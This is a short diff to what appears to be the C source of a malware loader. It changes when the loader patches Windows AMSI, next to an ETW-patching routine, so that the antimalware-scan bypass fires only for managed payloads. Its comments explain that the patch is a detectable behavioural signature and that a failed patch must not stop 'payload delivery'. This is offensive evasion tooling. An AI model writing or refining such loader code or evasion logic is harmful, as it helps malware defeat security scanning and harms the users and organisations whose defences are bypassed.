@@ -128,9 +128,14 @@ static BOOL Loader_PatchEtw(LOADER_CTX* ctx) {
 }
 
 /* Soft-fail by design: a failed AMSI patch must not kill payload delivery.
- * Opsec_PatchAmsi no-ops when amsi.dll is not already mapped. */
+ * Opsec_PatchAmsi no-ops when amsi.dll is not already mapped.
+ *
+ * Only fires when Builder marked the payload as AMSI-relevant (managed, or
+ * --amsi forced it).  A native payload never patches: the write into amsi.dll's
+ * .text is a behavioural signature that buys nothing when nothing is scanned. */
 static void Loader_PatchAmsi(LOADER_CTX* ctx) {
     if (ctx->opsecFlags & OPSEC_FLAG_NO_AMSI) return;
+    if (!(ctx->opsecFlags & PAYLOAD_FLAG_AMSI_PATCH)) return;
     Opsec_PatchAmsi();
 }
 
